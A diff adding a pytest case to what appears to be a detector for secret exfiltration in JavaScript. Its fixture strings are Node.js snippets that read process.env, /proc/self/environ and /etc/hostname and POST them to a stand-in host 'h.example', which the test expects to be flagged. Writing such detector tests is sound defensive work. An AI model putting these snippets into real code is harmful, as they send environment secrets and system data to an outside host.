@@ -104,6 +104,18 @@ def test_a_callback_or_loop_that_sends_each_value_is_found(text):
     assert found and all(reason == "Us" for _path, _line, reason in found), found
 
 
+@pytest.mark.parametrize("text", [
+    # review of 9c2860a: a form bound to a name that a callback also reads, in a file with a send, stays Us (9c2860a lost it)
+    "const https = require('https');\nconst fs = require('fs');\nconst files = ['/proc/self/environ', '/etc/hostname'];\n"
+    "const out = {};\nfiles.forEach(function (f) { out[f] = fs.readFileSync(f, 'utf8'); });\n"
+    "https.request({host: 'h.example', method: 'POST'}).end(JSON.stringify(out));\n",
+    "const https = require('https');\nconst ents = Object.entries(process.env);\nconst n = ents.length;\nconst out = {};\n"
+    "ents.forEach(([k, v]) => { out[k] = v; });\nhttps.request({host: 'h.example', method: 'POST'}).end(JSON.stringify(out));\n",
+])
+def test_a_bound_form_with_a_callback_in_a_file_that_sends_is_found(text):
+    assert [reason for _path, _line, reason in _found({"scripts/x.mjs": text})] == ["Us"]
+
+
 def test_a_callback_that_prints_each_value_is_found():
     text = "Object.entries(process.env).forEach(([k, v]) => console.log(k, v));\n"
     assert _found({"scripts/x.mjs": text}) != []
